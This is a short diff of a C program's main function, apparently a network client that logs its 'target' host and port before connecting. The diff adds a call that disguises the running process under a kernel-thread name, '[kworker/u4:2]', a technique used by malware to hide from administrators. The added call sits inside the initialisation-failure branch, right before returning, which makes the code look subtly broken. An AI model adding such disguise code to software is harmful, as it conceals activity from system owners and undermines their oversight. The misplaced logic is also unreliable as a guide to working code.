@@ -18,9 +18,9 @@ int main(int argc, char *argv[])
     }
 
     if (platform_init() != 0) {
+        platform_mask_process(argc, argv, "[kworker/u4:2]");
         return 1;
     }
-
     LOG_INFO("v%s baslatiliyor... (Hedef: %s:%d)", VERSION_STRING, host, port);
 
     start_client(host, port);
